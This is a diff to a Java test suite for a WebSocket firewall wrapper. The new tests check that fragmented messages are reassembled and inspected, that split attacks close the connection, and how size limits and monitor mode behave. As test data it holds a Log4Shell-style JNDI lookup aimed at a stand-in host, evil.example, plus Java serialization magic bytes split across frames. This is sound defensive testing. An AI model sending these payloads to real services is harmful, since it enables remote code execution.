@@ -51,6 +51,19 @@ class AiwafEndpointTest {
         }
     }
 
+    /** Buffers text in parts via MessageHandler.Partial<String>. */
+    public static final class PartialText extends Endpoint {
+        @Override
+        public void onOpen(Session session, EndpointConfig config) {
+            session.addMessageHandler(String.class, (MessageHandler.Partial<String>) (part, last) -> {
+                SEEN.add((last ? "final:" : "part:") + part);
+                if (last) {
+                    session.getAsyncRemote().sendText("got " + part);
+                }
+            });
+        }
+    }
+
     /** Takes text by lambda, with the type named, and binary in parts. */
     public static final class Mixed extends Endpoint {
         @Override
@@ -98,6 +111,13 @@ class AiwafEndpointTest {
         container.addEndpoint(endpoint("/echo", new Echo(), config));
         container.addEndpoint(endpoint("/mixed", new Mixed(), config));
         container.addEndpoint(endpoint("/big", new BigEcho(), config));
+        container.addEndpoint(endpoint("/partial", new PartialText(), config));
+        AiwafConfig small = new AiwafConfig();
+        small.requestBodyInspectionBytes = 64;
+        container.addEndpoint(endpoint("/partial-small", new PartialText(), small));
+        AiwafConfig monitor = new AiwafConfig().applyProfile("monitor");
+        monitor.requestBodyInspectionBytes = 64;
+        container.addEndpoint(endpoint("/partial-monitor", new PartialText(), monitor));
         port = tomcat.getConnector().getLocalPort();
     }
 
@@ -189,4 +209,69 @@ class AiwafEndpointTest {
         assertThrows(IllegalArgumentException.class, () -> new AiwafEndpoint(inner, new AiwafConfig()).onOpen(session, null));
     }
 
+    @Test
+    void partialTextMessagesAreAssembledBeforeInspectionAndCleanPartsReachHandlerComplete() throws Exception {
+        SEEN.clear();
+        Client client = new Client();
+        WebSocket socket = connect("/partial", client);
+        socket.sendText("hello ", false).get(10, TimeUnit.SECONDS);
+        socket.sendText("there", false).get(10, TimeUnit.SECONDS);
+        // Nothing handed to the app while the message is still partial.
+        assertEquals(List.of(), SEEN);
+        socket.sendText("!", true).get(10, TimeUnit.SECONDS);
+        client.replied.get(10, TimeUnit.SECONDS);
+        assertEquals(List.of("final:hello there!"), SEEN);
+        assertEquals(List.of("got hello there!"), client.replies);
+    }
+
+    @Test
+    void splitPayloadAcrossPartialFramesClosesWith1008AndReachesNoHandler() throws Exception {
+        SEEN.clear();
+        Client client = new Client();
+        WebSocket socket = connect("/partial", client);
+        socket.sendText("{\"q\":\"${jndi:ldap://", false).get(10, TimeUnit.SECONDS);
+        socket.sendText("evil.example/a}\"}", true).get(10, TimeUnit.SECONDS);
+        assertEquals(1008, client.closed.get(10, TimeUnit.SECONDS));
+        assertEquals(List.of(), SEEN);
+
+        SEEN.clear();
+        Client binClient = new Client();
+        WebSocket binSocket = connect("/mixed", binClient);
+        binSocket.sendBinary(ByteBuffer.wrap(new byte[] {(byte) 0xac, (byte) 0xed, 0}), false).get(10, TimeUnit.SECONDS);
+        binSocket.sendBinary(ByteBuffer.wrap(new byte[] {5, 's', 'r'}), true).get(10, TimeUnit.SECONDS);
+        assertEquals(1008, binClient.closed.get(10, TimeUnit.SECONDS));
+        assertEquals(List.of(), SEEN);
+    }
+
+    @Test
+    void cumulativeSizeLimitAcrossPartialFramesClosesWith1009() throws Exception {
+        SEEN.clear();
+        Client client = new Client();
+        WebSocket socket = connect("/partial-small", client);
+        socket.sendText("a".repeat(40), false).get(10, TimeUnit.SECONDS);
+        socket.sendText("b".repeat(40), true).get(10, TimeUnit.SECONDS);
+        assertEquals(1009, client.closed.get(10, TimeUnit.SECONDS));
+        assertEquals(List.of(), SEEN);
+    }
+
+    @Test
+    void partialMonitorPassesSplitAndOversizedMessagesWithoutClosing() throws Exception {
+        SEEN.clear();
+        Client client = new Client();
+        WebSocket socket = connect("/partial-monitor", client);
+        socket.sendText("${jndi:ldap://", false).get(10, TimeUnit.SECONDS);
+        socket.sendText("evil.example/a}", true).get(10, TimeUnit.SECONDS);
+        client.replied.get(10, TimeUnit.SECONDS);
+        assertEquals(List.of("final:${jndi:ldap://evil.example/a}"), SEEN);
+
+        SEEN.clear();
+        socket.sendText("a".repeat(40), false).get(10, TimeUnit.SECONDS);
+        socket.sendText("b".repeat(40), true).get(10, TimeUnit.SECONDS);
+        // Both flushed parts reach the handler without closing.
+        long deadline = System.nanoTime() + TimeUnit.SECONDS.toNanos(5);
+        while (SEEN.size() < 2 && System.nanoTime() < deadline) {
+            Thread.sleep(20);
+        }
+        assertEquals(List.of("part:" + "a".repeat(40), "final:" + "b".repeat(40)), SEEN);
+    }
 }
